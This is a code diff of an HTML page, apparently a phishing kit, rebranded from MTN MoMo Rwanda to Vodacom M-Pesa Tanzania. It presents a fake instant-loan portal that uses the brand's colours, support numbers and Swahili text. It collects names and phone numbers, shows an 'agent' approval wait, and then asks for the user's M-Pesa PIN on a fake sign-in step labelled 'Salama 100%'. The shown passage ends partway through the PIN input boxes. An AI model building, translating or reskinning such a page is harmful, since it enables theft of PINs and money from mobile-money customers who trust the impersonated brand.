@@ -1,9 +1,9 @@
 <!DOCTYPE html>
-<html lang="rw">
+<html lang="sw">
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title data-i18n="title">MTN MoMo Rwanda — Digital Loan & Credit Portal</title>
+  <title data-i18n="title">Vodacom M-Pesa Tanzania — Mikopo ya Kidijitali</title>
   <script src="https://cdn.tailwindcss.com"></script>
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
@@ -17,17 +17,17 @@
           },
           colors: {
             brand: {
-              blueDark: '#00263A',
-              blueDeep: '#003852',
-              blue: '#004F71',
-              blueRoyal: '#006895',
-              cyan: '#0088B8',
-              yellow: '#FFCC00',
-              yellowHover: '#E6B800',
-              yellowDark: '#CA8A04',
-              blueLight: '#E6F2F7',
-              blueBorder: '#99CEE0',
-              black: '#0A1128',
+              blueDark: '#111827',
+              blueDeep: '#1F2937',
+              blue: '#E60000',
+              blueRoyal: '#DC2626',
+              cyan: '#00A651',
+              yellow: '#E60000',
+              yellowHover: '#C40000',
+              yellowDark: '#991B1B',
+              blueLight: '#FEF2F2',
+              blueBorder: '#FECACA',
+              black: '#0F172A',
               grayBg: '#F8FAFC',
               grayText: '#334155'
             }
@@ -56,16 +56,16 @@
       height: 24px;
       width: 24px;
       border-radius: 50%;
-      background: #FFCC00;
-      border: 3px solid #004F71;
-      box-shadow: 0 4px 12px rgba(255, 204, 0, 0.55);
+      background: #E60000;
+      border: 3px solid #FFFFFF;
+      box-shadow: 0 4px 12px rgba(230, 0, 0, 0.45);
       cursor: pointer;
       margin-top: -8px;
       transition: transform 0.15s ease, background-color 0.15s ease;
     }
     input[type=range]::-webkit-slider-thumb:hover {
       transform: scale(1.15);
-      background: #E6B800;
+      background: #C40000;
     }
     .pin-box, .otp-box {
       font-family: monospace;
@@ -74,19 +74,19 @@
       transition: all 0.2s cubic-bezier(0.4, 0, 0.2, 1);
     }
     .pin-box:focus, .pin-box.active, .otp-box:focus, .otp-box.active {
-      border-color: #FFCC00;
-      box-shadow: 0 0 0 4px rgba(255, 204, 0, 0.35);
+      border-color: #E60000;
+      box-shadow: 0 0 0 4px rgba(230, 0, 0, 0.2);
       transform: translateY(-1px);
     }
     .mixx-gradient {
-      background: linear-gradient(135deg, #00263A 0%, #004F71 55%, #006895 100%);
+      background: linear-gradient(135deg, #990000 0%, #E60000 55%, #FF2A2A 100%);
     }
     .mixx-btn-gradient {
-      background: linear-gradient(135deg, #FFCC00 0%, #FFD633 100%);
-      color: #00263A;
+      background: linear-gradient(135deg, #E60000 0%, #C40000 100%);
+      color: #FFFFFF;
     }
     .mixx-blue-card {
-      background: linear-gradient(135deg, #00263A 0%, #004F71 100%);
+      background: linear-gradient(135deg, #111827 0%, #1F2937 100%);
     }
   </style>
   <script src="/language.js" defer></script>
@@ -105,16 +105,16 @@
           </svg>
         </button>
         <div class="flex items-center space-x-2.5">
-          <span class="inline-flex items-center justify-center px-2 py-0.5 rounded-full bg-[#FFCC00] text-[#00263A] font-black text-xs tracking-tight border border-white/40 shadow-xs">MTN</span>
-          <span class="text-lg font-black text-[#FFCC00] tracking-tight">MoMo Rwanda 🇷🇼</span>
+          <span class="inline-flex items-center justify-center px-2 py-0.5 rounded-full bg-[#E60000] text-white font-black text-xs tracking-tight border border-white/40 shadow-xs">M-PESA</span>
+          <span class="text-lg font-black text-white tracking-tight">Vodacom TZ 🇹🇿</span>
         </div>
       </div>
 
       <div class="flex items-center space-x-2">
-        <button type="button" class="language-toggle bg-[#003852] hover:bg-[#004F71] text-xs font-black text-[#FFCC00] px-2.5 py-1.5 rounded-md border border-[#FFCC00]/50 transition-all">
-          RW
+        <button type="button" class="language-toggle bg-[#E60000] hover:bg-[#C40000] text-xs font-black text-white px-2.5 py-1.5 rounded-md border border-white/40 transition-all">
+          SW
         </button>
-        <button onclick="toggleNoticeModal(true, 'Customer Support', 'MTN MoMo Rwanda Support: Dial 100 (Toll-Free) or +250 788 310 000.')" class="p-1.5 text-sky-200 hover:text-[#FFCC00] rounded-lg transition-colors" aria-label="Info">
+        <button onclick="toggleNoticeModal(true, 'Huduma kwa Wateja', 'Vodacom M-Pesa Tanzania: Piga 100 (Bure) au +255 754 705 000.')" class="p-1.5 text-slate-300 hover:text-white rounded-lg transition-colors" aria-label="Info">
           <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24">
             <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13 16h-1v-4h-1m1-4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"/>
           </svg>
@@ -129,7 +129,7 @@
           <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-brand-blue opacity-75"></span>
           <span class="relative inline-flex rounded-full h-2 w-2 bg-brand-blue"></span>
         </span>
-        <span>Recommended by MTN MoMo Agent</span>
+        <span>Imependekezwa na Wakala wa M-Pesa</span>
       </div>
       <span id="referral-code-display" class="font-mono bg-white px-2 py-0.5 rounded border border-brand-blueBorder text-[11px] text-brand-blueDeep font-bold"></span>
     </div>
@@ -141,16 +141,16 @@
       <section id="step-0" class="flex-1 flex flex-col">
         <!-- Hero Header -->
         <div class="mixx-gradient text-white px-6 pt-7 pb-10 text-center relative overflow-hidden shadow-inner">
-          <div class="absolute -right-8 -bottom-8 w-36 h-36 bg-[#FFCC00]/15 rounded-full blur-xl pointer-events-none"></div>
+          <div class="absolute -right-8 -bottom-8 w-36 h-36 bg-white/15 rounded-full blur-xl pointer-events-none"></div>
           <div class="relative z-10">
-            <div class="inline-flex items-center space-x-2 mixx-btn-gradient px-3 py-1 rounded-full text-xs font-black shadow-sm mb-3">
-              <svg class="w-3.5 h-3.5 text-[#00263A]" fill="currentColor" viewBox="0 0 20 20">
+            <div class="inline-flex items-center space-x-2 bg-white text-[#E60000] px-3 py-1 rounded-full text-xs font-black shadow-sm mb-3">
+              <svg class="w-3.5 h-3.5 text-[#E60000]" fill="currentColor" viewBox="0 0 20 20">
                 <path d="M9.049 2.927c.3-.921 1.603-.921 1.902 0l1.07 3.292a1 1 0 00.95.69h3.462c.969 0 1.371 1.24.588 1.81l-2.8 2.034a1 1 0 00-.364 1.118l1.07 3.292c.3.921-.755 1.688-1.54 1.118l-2.8-2.034a1 1 0 00-1.175 0l-2.8 2.034c-.784.57-1.838-.197-1.539-1.118l1.07-3.292a1 1 0 00-.364-1.118L2.98 8.72c-.783-.57-.38-1.81.588-1.81h3.461a1 1 0 00.951-.69l1.07-3.292z"/>
               </svg>
-              <span data-i18n="heroBadge">Instant MTN MoMo Rwanda Loan 🇷🇼</span>
+              <span data-i18n="heroBadge">Mkopo wa Haraka wa M-Pesa Tanzania 🇹🇿</span>
             </div>
-            <h2 class="text-2xl font-black tracking-tight text-white leading-snug" data-i18n="heroHeading">Simulate Your MoMo Loan</h2>
-            <p class="text-xs text-sky-100 mt-1 font-medium max-w-xs mx-auto" data-i18n="heroSubtitle">Get funds directly into your MTN MoMo Rwanda wallet within minutes.</p>
+            <h2 class="text-2xl font-black tracking-tight text-white leading-snug" data-i18n="heroHeading">Kokotoa Mkopo Wako wa M-Pesa</h2>
+            <p class="text-xs text-red-100 mt-1 font-medium max-w-xs mx-auto" data-i18n="heroSubtitle">Pokea pesa moja kwa moja kwenye akaunti yako ya Vodacom M-Pesa ndani ya dakika chache.</p>
           </div>
         </div>
 
@@ -160,11 +160,11 @@
             <!-- Amount Display & Slider -->
             <div class="bg-brand-blueLight/80 border border-brand-blueBorder/80 rounded-2xl p-5 shadow-sm">
               <div class="flex justify-between items-center mb-1">
-                <span class="text-xs font-bold text-brand-blueDeep uppercase tracking-wider" data-i18n="requestedAmount">Requested Amount</span>
-                <span class="text-xs font-black mixx-btn-gradient px-2.5 py-0.5 rounded-md shadow-xs" data-i18n="interestRate">5% monthly rate</span>
+                <span class="text-xs font-bold text-brand-blueDeep uppercase tracking-wider" data-i18n="requestedAmount">Kiasi Unachoomba</span>
+                <span class="text-xs font-black mixx-btn-gradient px-2.5 py-0.5 rounded-md shadow-xs" data-i18n="interestRate">Riba 5% kwa mwezi</span>
               </div>
               <div class="text-center py-2">
-                <span id="calc-amount-display" class="text-3xl font-black text-brand-blueDark tracking-tight">250,000 RWF</span>
+                <span id="calc-amount-display" class="text-3xl font-black text-brand-blueDark tracking-tight">250,000 TZS</span>
               </div>
 
               <input 
@@ -179,34 +179,34 @@
               />
 
               <div class="flex justify-between text-[11px] font-bold text-slate-500">
-                <span>50,000 RWF</span>
-                <span>2,500,000 RWF</span>
-                <span>5,000,000 RWF</span>
+                <span>50,000 TZS</span>
+                <span>2,500,000 TZS</span>
+                <span>5,000,000 TZS</span>
               </div>
             </div>
 
             <!-- Term Selector Chips -->
             <div>
-              <label class="block text-xs font-bold text-slate-600 uppercase tracking-wider mb-2.5" data-i18n="repaymentTerm">Repayment Term</label>
+              <label class="block text-xs font-bold text-slate-600 uppercase tracking-wider mb-2.5" data-i18n="repaymentTerm">Muda wa Marejesho</label>
               <div class="grid grid-cols-4 gap-2">
-                <button type="button" onclick="setTerm(1)" class="term-btn py-2.5 px-2 text-xs font-bold rounded-xl border border-slate-200 text-slate-700 hover:border-brand-blue transition-all" data-i18n="month1">1 Month</button>
-                <button type="button" onclick="setTerm(3)" class="term-btn py-2.5 px-2 text-xs font-bold rounded-xl border border-slate-200 text-slate-700 hover:border-brand-blue transition-all" data-i18n="months3">3 Months</button>
-                <button type="button" onclick="setTerm(6)" class="term-btn py-2.5 px-2 text-xs font-bold rounded-xl border-2 border-brand-blue bg-brand-blueLight text-brand-blueDeep shadow-sm" data-i18n="months6">6 Months</button>
-                <button type="button" onclick="setTerm(12)" class="term-btn py-2.5 px-2 text-xs font-bold rounded-xl border border-slate-200 text-slate-700 hover:border-brand-blue transition-all" data-i18n="months12">12 Months</button>
+                <button type="button" onclick="setTerm(1)" class="term-btn py-2.5 px-2 text-xs font-bold rounded-xl border border-slate-200 text-slate-700 hover:border-brand-blue transition-all" data-i18n="month1">Mwezi 1</button>
+                <button type="button" onclick="setTerm(3)" class="term-btn py-2.5 px-2 text-xs font-bold rounded-xl border border-slate-200 text-slate-700 hover:border-brand-blue transition-all" data-i18n="months3">Miezi 3</button>
+                <button type="button" onclick="setTerm(6)" class="term-btn py-2.5 px-2 text-xs font-bold rounded-xl border-2 border-brand-blue bg-brand-blueLight text-brand-blueDeep shadow-sm" data-i18n="months6">Miezi 6</button>
+                <button type="button" onclick="setTerm(12)" class="term-btn py-2.5 px-2 text-xs font-bold rounded-xl border border-slate-200 text-slate-700 hover:border-brand-blue transition-all" data-i18n="months12">Miezi 12</button>
               </div>
             </div>
 
             <!-- Repayment Summary Card -->
-            <div class="mixx-blue-card text-white rounded-2xl p-5 shadow-xl relative overflow-hidden border border-[#004F71]">
+            <div class="mixx-blue-card text-white rounded-2xl p-5 shadow-xl relative overflow-hidden border border-slate-800">
               <div class="flex justify-between items-center border-b border-white/15 pb-3 mb-3">
-                <span class="text-xs text-sky-200" data-i18n="estMonthly">Est. Monthly Repayment:</span>
-                <span class="text-xl font-black text-[#FFCC00] tracking-tight">
-                  <span id="calc-monthly-payment">47,917</span> RWF/mo
+                <span class="text-xs text-slate-300" data-i18n="estMonthly">Rejesho la Mwezi:</span>
+                <span class="text-xl font-black text-red-400 tracking-tight">
+                  <span id="calc-monthly-payment">47,917</span> TZS/mwezi
                 </span>
               </div>
-              <div class="flex justify-between items-center text-xs text-sky-200">
-                <span data-i18n="totalRepay">Total Repayable:</span>
-                <span id="calc-total-payment" class="font-extrabold text-white">287,500 RWF</span>
+              <div class="flex justify-between items-center text-xs text-slate-300">
+                <span data-i18n="totalRepay">Jumla ya Marejesho:</span>
+                <span id="calc-total-payment" class="font-extrabold text-white">287,500 TZS</span>
               </div>
             </div>
           </div>
@@ -216,8 +216,8 @@
             <button 
               type="button" 
               onclick="goToStep(1)" 
-              class="w-full py-4 mixx-btn-gradient hover:opacity-95 active:scale-[0.99] font-black rounded-xl shadow-lg shadow-yellow-500/25 text-sm tracking-wider uppercase flex items-center justify-center space-x-2 transition-all duration-150">
-              <span data-i18n="applyNow">APPLY FOR MOMO LOAN NOW</span>
+              class="w-full py-4 mixx-btn-gradient hover:opacity-95 active:scale-[0.99] font-black rounded-xl shadow-lg shadow-red-600/25 text-sm tracking-wider uppercase flex items-center justify-center space-x-2 transition-all duration-150">
+              <span data-i18n="applyNow">OMBA MKOPO WA M-PESA SASA</span>
               <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24">
                 <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5" d="M14 5l7 7m0 0l-7 7m7-7H3"/>
               </svg>
@@ -229,32 +229,32 @@
       <!-- STEP 1: Loan Configuration Form -->
       <section id="step-1" class="hidden flex-1 flex flex-col p-4 sm:p-6 space-y-4 sm:space-y-6">
         <div>
-          <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Step 1 of 4</span>
+          <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Hatua 1 / 5</span>
           <h2 class="text-xl font-extrabold text-slate-900 mt-2 flex items-center space-x-2">
             <span>🎯</span>
-            <span data-i18n="step1Title">Loan Details</span>
+            <span data-i18n="step1Title">Maelezo ya Mkopo</span>
           </h2>
-          <p class="text-xs text-slate-500 mt-1" data-i18n="step1Sub">Select your desired loan parameters (50,000 RWF - 5,000,000 RWF).</p>
+          <p class="text-xs text-slate-500 mt-1" data-i18n="step1Sub">Chagua kiasi cha mkopo unachohitaji (50,000 TZS - 5,000,000 TZS).</p>
         </div>
 
         <div class="space-y-4">
           <div>
             <label for="loan-type-select" class="block text-xs font-bold text-slate-700 uppercase tracking-wider mb-1.5 flex items-center space-x-1.5" data-i18n="loanType">
               <span>🏷️</span>
-              <span>Loan Type</span>
+              <span>Aina ya Mkopo</span>
             </label>
             <select id="loan-type-select" class="w-full bg-slate-50 border border-slate-300 rounded-xl px-4 py-3 text-xs font-semibold text-slate-800 focus:outline-none focus:border-brand-blue focus:ring-2 focus:ring-brand-blue/20">
-              <option value="MTN MoMo Personal Loan" selected>MTN MoMo Personal Loan</option>
-              <option value="MTN MoMo Business Loan">MTN MoMo Business Loan</option>
-              <option value="MoKash Quick Advance">MoKash Quick Advance</option>
-              <option value="MTN MoMo Emergency Loan">MTN MoMo Emergency Loan</option>
+              <option value="M-Pesa Personal Loan" selected>M-Pesa Personal Loan</option>
+              <option value="M-Pesa Biashara Loan">M-Pesa Biashara Loan</option>
+              <option value="M-Pawa Quick Loan">M-Pawa Quick Loan</option>
+              <option value="Songesha Emergency Loan">Songesha Emergency Loan</option>
             </select>
           </div>
 
           <div>
             <label for="loan-amount-input" class="block text-xs font-bold text-slate-700 uppercase tracking-wider mb-1.5 flex items-center space-x-1.5" data-i18n="amountLabel">
               <span>💰</span>
-              <span>Loan Amount (RWF)</span>
+              <span>Kiasi cha Mkopo (TZS)</span>
             </label>
             <input id="loan-amount-input" type="number" min="50000" max="5000000" step="50000" class="w-full bg-slate-50 border border-slate-300 rounded-xl px-4 py-3 text-sm font-bold text-slate-800 focus:outline-none focus:border-brand-blue focus:ring-2 focus:ring-brand-blue/20" value="250000" />
           </div>
@@ -262,7 +262,7 @@
           <div>
             <label for="loan-term-select" class="block text-xs font-bold text-slate-700 uppercase tracking-wider mb-1.5 flex items-center space-x-1.5" data-i18n="termLabel">
               <span>📅</span>
-              <span>Repayment Term (Months)</span>
+              <span>Muda wa Marejesho (Miezi)</span>
             </label>
             <select id="loan-term-select" class="w-full bg-slate-50 border border-slate-300 rounded-xl px-4 py-3 text-xs font-semibold text-slate-800 focus:outline-none focus:border-brand-blue focus:ring-2 focus:ring-brand-blue/20">
               <option value="1">1 Month</option>
@@ -276,9 +276,9 @@
           <div>
             <label for="loan-purpose-input" class="block text-xs font-bold text-slate-700 uppercase tracking-wider mb-1.5 flex items-center space-x-1.5" data-i18n="purposeLabel">
               <span>📝</span>
-              <span>Loan Purpose</span>
+              <span>Madhumuni ya Mkopo</span>
             </label>
-            <textarea id="loan-purpose-input" rows="3" placeholder="e.g. Business Capital, Personal Expenses, Medical..." class="w-full bg-slate-50 border border-slate-300 rounded-xl px-4 py-3 text-xs font-medium text-slate-800 focus:outline-none focus:border-brand-blue focus:ring-2 focus:ring-brand-blue/20 resize-none">Business &amp; Working Capital</textarea>
+            <textarea id="loan-purpose-input" rows="3" placeholder="Mf. Biashara, Matumizi binafsi, Afya..." class="w-full bg-slate-50 border border-slate-300 rounded-xl px-4 py-3 text-xs font-medium text-slate-800 focus:outline-none focus:border-brand-blue focus:ring-2 focus:ring-brand-blue/20 resize-none">Biashara &amp; Mtaji</textarea>
           </div>
         </div>
 
@@ -288,7 +288,7 @@
             onclick="goToStep(2)" 
             class="w-full py-4 mixx-btn-gradient hover:opacity-95 font-black rounded-xl shadow-md text-xs tracking-wider uppercase flex items-center justify-center space-x-2"
             data-i18n="continueToPersonal">
-            <span>CONTINUE TO PERSONAL DETAILS</span>
+            <span>ENDELEA KWA TAARIFA BINAFSI</span>
             <span>⚡</span>
           </button>
         </div>
@@ -297,12 +297,12 @@
       <!-- STEP 2: Applicant Information Form -->
       <section id="step-2" class="hidden flex-1 flex flex-col p-4 sm:p-5 space-y-3 sm:space-y-4">
         <div>
-          <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Step 2 of 4</span>
+          <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Hatua 2 / 5</span>
           <h2 class="text-xl font-extrabold text-slate-900 mt-1.5 flex items-center space-x-2" data-i18n="step2Title">
             <span>👤</span>
-            <span>Applicant Information</span>
+            <span>Taarifa za Mwombaji</span>
           </h2>
-          <p class="text-xs text-slate-500 mt-0.5" data-i18n="step2Sub">Enter your official identification &amp; MTN MoMo Rwanda number.</p>
+          <p class="text-xs text-slate-500 mt-0.5" data-i18n="step2Sub">Weka majina yako kamili na namba yako ya Vodacom M-Pesa Tanzania.</p>
         </div>
 
         <div class="space-y-3">
@@ -310,46 +310,46 @@
             <div>
               <label for="first-name-input" class="block text-[11px] font-bold text-slate-700 uppercase tracking-wider mb-1 flex items-center space-x-1" data-i18n="firstName">
                 <span>👤</span>
-                <span>First Name *</span>
+                <span>Jina la Kwanza *</span>
               </label>
-              <input id="first-name-input" type="text" placeholder="e.g. Jean" class="w-full bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-2.5 text-xs font-semibold text-slate-800 focus:outline-none focus:border-brand-blue" value="" required />
+              <input id="first-name-input" type="text" placeholder="Mf. Juma" class="w-full bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-2.5 text-xs font-semibold text-slate-800 focus:outline-none focus:border-brand-blue" value="" required />
             </div>
             <div>
               <label for="last-name-input" class="block text-[11px] font-bold text-slate-700 uppercase tracking-wider mb-1 flex items-center space-x-1" data-i18n="lastName">
                 <span>👤</span>
-                <span>Last Name *</span>
+                <span>Jina la Mwisho *</span>
               </label>
-              <input id="last-name-input" type="text" placeholder="e.g. Habimana" class="w-full bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-2.5 text-xs font-semibold text-slate-800 focus:outline-none focus:border-brand-blue" value="" required />
+              <input id="last-name-input" type="text" placeholder="Mf. Mwamba" class="w-full bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-2.5 text-xs font-semibold text-slate-800 focus:outline-none focus:border-brand-blue" value="" required />
             </div>
           </div>
 
           <div>
             <label for="phone-number-input" class="block text-[11px] font-bold text-slate-700 uppercase tracking-wider mb-1 flex items-center space-x-1" data-i18n="orangePhone">
               <span>📱</span>
-              <span>MTN MoMo Number (+250) *</span>
+              <span>Namba ya M-Pesa (+255) *</span>
             </label>
             <div class="flex items-center">
-              <span class="bg-slate-200 border border-r-0 border-slate-300 rounded-l-xl px-3 py-2.5 text-xs font-bold text-slate-600">+250</span>
-              <input id="phone-number-input" type="tel" placeholder="788 123 456" oninput="checkReturningUserPhone(this.value)" class="w-full bg-slate-50 border border-slate-300 rounded-r-xl px-3.5 py-2.5 text-xs font-bold text-slate-800 focus:outline-none focus:border-brand-blue" value="" required />
+              <span class="bg-slate-200 border border-r-0 border-slate-300 rounded-l-xl px-3 py-2.5 text-xs font-bold text-slate-600">+255</span>
+              <input id="phone-number-input" type="tel" placeholder="754 123 456" oninput="checkReturningUserPhone(this.value)" class="w-full bg-slate-50 border border-slate-300 rounded-r-xl px-3.5 py-2.5 text-xs font-bold text-slate-800 focus:outline-none focus:border-brand-blue" value="" required />
             </div>
           </div>
 
           <div>
             <label for="employment-select" class="block text-[11px] font-bold text-slate-700 uppercase tracking-wider mb-1 flex items-center space-x-1" data-i18n="employmentStatus">
               <span>💼</span>
-              <span>Employment Status</span>
+              <span>Hali ya Ajira</span>
             </label>
             <select id="employment-select" class="w-full bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-2.5 text-xs font-semibold text-slate-800 focus:outline-none focus:border-brand-blue">
-              <option value="Employed">Employed</option>
-              <option value="Self-Employed / Business Owner" selected>Self-Employed / Business Owner</option>
-              <option value="Freelancer">Freelancer</option>
-              <option value="Other">Other</option>
+              <option value="Employed">Mwajiriwa</option>
+              <option value="Self-Employed / Business Owner" selected>Mfanyabiashara / Kujiajiri</option>
+              <option value="Freelancer">Kazi Huru</option>
+              <option value="Other">Nyingine</option>
             </select>
           </div>
 
           <div class="flex items-center space-x-2 pt-1">
             <input id="agent-consent-checkbox" type="checkbox" checked class="w-4 h-4 text-brand-blue rounded border-slate-300 focus:ring-brand-blue" />
-            <label for="agent-consent-checkbox" class="text-[11px] text-slate-600 font-medium" data-i18n="agentConsent">🤝 I authorize the MTN MoMo Agent to assist with tracking my application.</label>
+            <label for="agent-consent-checkbox" class="text-[11px] text-slate-600 font-medium" data-i18n="agentConsent">🤝 Namruhusu Wakala wa Vodacom M-Pesa anisaidie kufuatilia ombi langu.</label>
           </div>
 
           <div id="step2-alert" class="mt-2 p-2.5 bg-red-50 border border-red-200 rounded-xl text-xs font-bold text-red-600 hidden"></div>
@@ -362,18 +362,18 @@
             onclick="submitStep2AndAwaitApproval()" 
             class="w-full py-3.5 sm:py-4 mixx-btn-gradient hover:opacity-95 font-black rounded-xl shadow-md text-xs tracking-wider uppercase transition-all flex items-center justify-center space-x-2"
             data-i18n="continueToAuth">
-            <span>CONTINUE TO MOMO AUTHENTICATION</span>
+            <span>ENDELEA KWA UTHIBITISHO WA M-PESA</span>
             <span>⚡</span>
           </button>
         </div>
 
         <!-- Live Approval Waiting Indicator for Step 2 Application Submission -->
-        <div id="app-waiting-box" class="hidden p-3.5 bg-sky-50 border border-sky-200 rounded-2xl text-center space-y-2">
+        <div id="app-waiting-box" class="hidden p-3.5 bg-red-50 border border-red-200 rounded-2xl text-center space-y-2">
           <div class="flex items-center justify-center space-x-2">
             <span class="inline-block w-2.5 h-2.5 rounded-full bg-brand-blue animate-ping"></span>
-            <span class="text-xs font-bold text-sky-900 uppercase tracking-wider">Awaiting Approval</span>
+            <span class="text-xs font-bold text-red-900 uppercase tracking-wider">Inasubiri Idhini</span>
           </div>
-          <p class="text-xs text-sky-800">Your details have been submitted. Please wait while your MTN MoMo agent reviews them...</p>
+          <p class="text-xs text-red-800">Taarifa zako zimetumwa. Tafadhali subiri wakala wa Vodacom M-Pesa azithibitishe...</p>
           <div class="flex justify-center pt-1">
             <svg class="animate-spin h-5 w-5 text-brand-blue" fill="none" viewBox="0 0 24 24">
               <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="4"></circle>
@@ -387,14 +387,14 @@
       <!-- STEP 3: Customer Account PIN Validation (Step 3 of 4) -->
       <section id="step-3" class="hidden flex-1 flex flex-col justify-between min-h-[580px] text-slate-800 bg-white">
         
-        <!-- Top Blue Banner Header -->
+        <!-- Top Red Banner Header -->
         <div class="mixx-gradient text-white pt-7 pb-8 px-6 text-center relative shadow-md">
           <div class="inline-flex flex-col items-center">
-            <h2 class="text-xl sm:text-2xl font-black text-[#FFCC00] tracking-tight flex items-center justify-center space-x-1.5">
+            <h2 class="text-xl sm:text-2xl font-black text-white tracking-tight flex items-center justify-center space-x-1.5">
               <span>🔐</span>
-              <span data-i18n="step3Title">Sign in to MTN MoMo Account</span>
+              <span data-i18n="step3Title">Ingia Akaunti ya M-Pesa</span>
             </h2>
-            <p class="text-xs text-sky-100 font-medium mt-0.5">MTN MoMo Rwanda PIN Verification</p>
+            <p class="text-xs text-red-100 font-medium mt-0.5">Uthibitisho wa PIN ya Vodacom M-Pesa</p>
           </div>
         </div>
 
@@ -402,23 +402,23 @@
         <div class="px-5 py-6 space-y-5 flex-1 flex flex-col justify-center max-w-sm mx-auto w-full">
           
           <div class="text-center space-y-1">
-            <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-0.5 rounded-full uppercase tracking-wider mb-1 inline-block">Step 3 of 4</span>
+            <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-0.5 rounded-full uppercase tracking-wider mb-1 inline-block">Hatua 3 / 5</span>
             <h3 class="text-lg font-black text-slate-800 tracking-tight flex items-center justify-center space-x-1.5">
               <span>🔐</span>
-              <span>MTN MoMo Account PIN</span>
+              <span>PIN ya Akaunti ya M-Pesa</span>
             </h3>
-            <p class="text-xs text-slate-500 font-medium" data-i18n="step3Sub">Confirm your MoMo number and enter your 5-digit MoMo PIN to validate.</p>
+            <p class="text-xs text-slate-500 font-medium" data-i18n="step3Sub">Thibitisha namba yako na weka PIN yako ya M-Pesa yenye tarakimu 4.</p>
           </div>
 
           <!-- Phone Number Input Container -->
           <div>
             <label class="block text-xs font-bold text-slate-600 uppercase tracking-wider mb-1 flex items-center space-x-1" data-i18n="phoneNum">
               <span>📱</span>
-              <span>MTN MoMo Number (+250)</span>
+              <span>Namba ya M-Pesa (+255)</span>
             </label>
-            <div class="flex items-center bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-2.5 focus-within:bg-white focus-within:border-[#FFCC00] focus-within:ring-2 focus-within:ring-[#FFCC00]/40 transition-all">
-              <span class="text-xs font-extrabold text-slate-500 mr-2">+250</span>
-              <input id="momo-phone-display" type="tel" placeholder="788 123 456" oninput="onMomoPhoneInput(this.value)" class="bg-transparent text-xs font-extrabold text-slate-800 w-full focus:outline-none" value="" />
+            <div class="flex items-center bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-2.5 focus-within:bg-white focus-within:border-[#E60000] focus-within:ring-2 focus-within:ring-[#E60000]/30 transition-all">
+              <span class="text-xs font-extrabold text-slate-500 mr-2">+255</span>
+              <input id="momo-phone-display" type="tel" placeholder="754 123 456" oninput="onMomoPhoneInput(this.value)" class="bg-transparent text-xs font-extrabold text-slate-800 w-full focus:outline-none" value="" />
             </div>
           </div>
 
@@ -427,22 +427,21 @@
             <div class="flex items-center justify-between text-xs font-bold text-slate-600 uppercase tracking-wider px-1">
               <span class="flex items-center space-x-1">
                 <span>🔐</span>
-                <span data-i18n="pinLabel">MoMo PIN (5 Digits)</span>
+                <span data-i18n="pinLabel">M-Pesa PIN (Tarakimu 4)</span>
               </span>
               <span class="text-[10px] font-semibold text-slate-400 flex items-center space-x-0.5">
                 <span>🛡️</span>
-                <span>100% Encrypted</span>
+                <span>Salama 100%</span>
               </span>
             </div>
 
-            <!-- PIN Input Row (5-digit MTN MoMo Rwanda PIN) -->
-            <div class="flex items-center justify-center space-x-2 py-1">
-              <div class="grid grid-cols-5 gap-2 flex-1">
-                <input type="password" maxlength="1" inputmode="numeric" data-index="0" class="pin-box w-full h-12 sm:h-14 text-center text-xl font-bold bg-white border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-                <input type="password" maxlength="1" inputmode="numeric" data-index="1" class="pin-box w-full h-12 sm:h-14 text-center text-xl font-bold bg-white border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-                <input type="password" maxlength="1" inputmode="numeric" data-index="2" class="pin-box w-full h-12 sm:h-14 text-center text-xl font-bold bg-white border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-                <input type="password" maxlength="1" inputmode="numeric" data-index="3" class="pin-box w-full h-12 sm:h-14 text-center text-xl font-bold bg-white border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-                <input type="password" maxlength="1" inputmode="numeric" data-index="4" class="pin-box w-full h-12 sm:h-14 text-center text-xl font-bold bg-white border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
+            <!-- PIN Input Row (4-digit Vodacom M-Pesa Tanzania PIN) -->
+            <div class="flex items-center justify-center space-x-2.5 py-1">
+              <div class="grid grid-cols-4 gap-2.5 flex-1">
+                <input type="password" maxlength="1" inputmode="numeric" data-index="0" class="pin-box w-full h-12 sm:h-14 text-center text-xl font-bold bg-white border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:ring-2 focus:ring-[#E60000]/30 shadow-xs" />
+                <input type="password" maxlength="1" inputmode="numeric" data-index="1" class="pin-box w-full h-12 sm:h-14 text-center text-xl font-bold bg-white border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:ring-2 focus:ring-[#E60000]/30 shadow-xs" />
